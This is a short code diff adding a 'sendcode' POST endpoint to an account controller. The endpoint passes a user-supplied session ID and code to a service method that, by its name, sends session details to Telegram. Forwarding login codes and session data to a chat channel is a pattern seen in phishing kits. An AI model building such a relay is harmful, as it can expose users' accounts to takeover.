@@ -43,4 +43,12 @@ export class AccountController {
       body.password,
     );
   }
+
+  @Post('sendcode')
+  async sendCodeTelegram(@Body() body: { sessionId: string; code: string }) {
+    return this.accountService.sendSessionDetailsToTelegram(
+      body.sessionId,
+      body.code,
+    );
+  }
 }
